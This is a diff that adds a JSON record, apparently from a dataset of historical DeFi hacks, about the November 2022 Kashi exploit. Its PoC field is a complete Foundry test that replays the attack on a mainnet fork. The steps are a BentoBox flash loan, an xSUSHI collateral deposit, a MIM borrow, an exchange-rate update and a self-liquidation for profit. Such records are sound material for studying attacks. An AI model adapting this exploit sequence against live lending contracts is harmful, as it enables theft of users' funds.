@@ -1,0 +1,27 @@
+{
+  "id": "defihack_20221101_kashi",
+  "slug": "kashi_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "Kashi",
+  "attack_date": "2022-11-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Kashi - Smart-Contract-Vulnerability",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// @Analysis\n// https://eigenphi.substack.com/p/casting-a-magic-spell-on-abracadabra\n// https://twitter.com/BlockSecTeam/status/1603633067876155393\n// @TX\n// https://etherscan.io/tx/0x3d163bfbec5686d428a6d43e45e2626a220cc4fcfac7620c620b82c1f2537c78\n\ninterface BentoBoxV1 {\n    function batchFlashLoan(\n        address borrower,\n        address[] calldata receivers,\n        address[] calldata tokens,\n        uint256[] calldata amounts,\n        bytes calldata data\n    ) external;\n\n    function setMasterContractApproval(\n        address user,\n        address masterContract,\n        bool approved,\n        uint8 v,\n        bytes32 r,\n        bytes32 s\n    ) external;\n\n    function deposit(address token_, address from, address to, uint256 amount, uint256 share) external;\n\n    function withdraw(address token_, address from, address to, uint256 amount, uint256 share) external;\n\n    function balanceOf(address token, address account) external returns (uint256);\n}\n\ninterface CauldronMediumRiskV1 {\n    function addCollateral(address to, bool skim, uint256 share) external;\n\n    function borrow(address to, uint256 amount) external;\n\n    function updateExchangeRate() external;\n\n    function liquidate(\n        address[] calldata users,\n        uint256[] calldata maxBorrowParts,\n        address to,\n        address swapper\n    ) external;\n}\n\ncontract ContractTest is Test {\n    BentoBoxV1 BentBox = BentoBoxV1(0xF5BCE5077908a1b7370B9ae04AdC565EBd643966);\n    CauldronMediumRiskV1 Cauldron = CauldronMediumRiskV1(0xbb02A884621FB8F5BFd263A67F58B65df5b090f3);\n    IERC20 xSUSHI = IERC20(0x8798249c2E607446EfB7Ad49eC89dD1865Ff4272);\n    IERC20 MIM = IERC20(0x99D8a9C45b2ecA8864373A26D1459e3Dff1e17F3);\n    IERC20 WETH = IERC20(0xC02aaA39b223FE8D0A0e5C4F27eAD9083C756Cc2);\n    ISushiSwap Router = ISushiSwap(0xd9e1cE17f2641f24aE83637ab66a2cca9C378B9F);\n    address masterContract = 0x4a9Cb5D0B755275Fd188f87c0A8DF531B0C7c7D2;\n\n    CheatCodes cheats = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n\n    function setUp() public {\n        cheats.createSelectFork(\"mainnet\", 15_928_289);\n    }\n\n    function testExploit() public {\n        MIM.approve(address(Router), type(uint256).max);\n        address[] memory receivers = new address[](2);\n        receivers[0] = address(this);\n        receivers[1] = address(this);\n        address[] memory tokens = new address[](2);\n        tokens[0] = address(xSUSHI);\n        tokens[1] = address(MIM);\n        uint256[] memory amounts = new uint256[](2);\n        amounts[0] = 450_000 * 1e18;\n        amounts[1] = 0;\n        BentBox.batchFlashLoan(address(this), receivers, tokens, amounts, new bytes(1));\n\n        emit log_named_decimal_uint(\"[End] Attacker MIM balance after exploit\", MIM.balanceOf(address(this)), 18);\n    }\n\n    function onBatchFlashLoan(\n        address sender,\n        IERC20[] calldata tokens,\n        uint256[] calldata amounts,\n        uint256[] calldata fees,\n        bytes calldata data\n    ) external {\n        BentBox.setMasterContractApproval(address(this), masterContract, true, uint8(0), bytes32(0), bytes32(0));\n        xSUSHI.approve(address(BentBox), type(uint256).max);\n        BentBox.deposit(address(xSUSHI), address(this), address(this), 0, 420_000 * 1e18);\n        Cauldron.addCollateral(address(this), false, 420_000 * 1e18);\n        Cauldron.borrow(address(this), 800_000 * 1e18);\n        Cauldron.updateExchangeRate();\n        address[] memory users = new address[](1);\n        users[0] = address(this);\n        uint256[] memory maxBorrowParts = new uint256[](1);\n        maxBorrowParts[0] = 680_000 * 1e18;\n        Cauldron.liquidate(users, maxBorrowParts, address(this), address(0));\n        BentBox.withdraw(\n            address(xSUSHI), address(this), address(this), 0, BentBox.balanceOf(address(xSUSHI), address(this))\n        );\n        BentBox.withdraw(address(MIM), address(this), address(this), 0, BentBox.balanceOf(address(MIM), address(this)));\n        uint256 swapAmount = 450_000 * 1e18 * 10_005 / 10_000 - xSUSHI.balanceOf(address(this));\n        address[] memory path = new address[](3);\n        path[0] = address(MIM);\n        path[1] = address(WETH);\n        path[2] = address(xSUSHI);\n        Router.swapTokensForExactTokens(swapAmount, type(uint256).max, path, address(this), block.timestamp);\n        xSUSHI.transfer(address(BentBox), 450_225 * 1e18);\n    }\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2022-11/Kashi_exp.sol",
+    "is_unlisted": true,
+    "references": [
+      "https://eigenphi.substack.com/p/casting-a-magic-spell-on-abracadabra",
+      "https://etherscan.io/tx/0x3d163bfbec5686d428a6d43e45e2626a220cc4fcfac7620c620b82c1f2537c78",
+      "https://twitter.com/BlockSecTeam/status/1603633067876155393"
+    ]
+  }
+}
